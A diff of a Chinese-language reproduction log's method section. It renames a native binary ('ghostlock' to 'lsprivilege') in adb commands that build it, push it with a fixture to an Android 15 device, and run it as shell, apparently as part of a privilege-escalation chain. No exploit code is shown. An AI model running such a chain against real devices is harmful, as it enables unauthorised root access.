@@ -11,9 +11,9 @@
 ## 方法（可复现）
 
 - 设备 `QV770MFGJ1`（A301SO，Android 15，`5.15.189-android13-8-00016-g51bba4309aac-ab14546557`）；
-- `make -C core -B android NDK_TOOLCHAIN=<ndk>/toolchains/llvm/prebuilt/darwin-x86_64/bin` ⇒ `adb push build/native/ghostlock /data/local/tmp/`；
+- `make -C core -B android NDK_TOOLCHAIN=<ndk>/toolchains/llvm/prebuilt/darwin-x86_64/bin` ⇒ `adb push build/native/lsprivilege /data/local/tmp/`；
 - `adb push core/fixtures/wire-43499-collide-F.framed /data/local/tmp/`（**夹具要与设备同步** —— 本轮踩过一次旧副本 ✓）；
-- `adb shell 'cd /data/local/tmp && ./ghostlock < wire-43499-collide-F.framed'`；
+- `adb shell 'cd /data/local/tmp && ./lsprivilege < wire-43499-collide-F.framed'`；
 - 前置：KernelSU 未加载（本链以 shell 身份跑 ✓）。
 
 ## 原始输出（逐字，2026-10-11 晚）
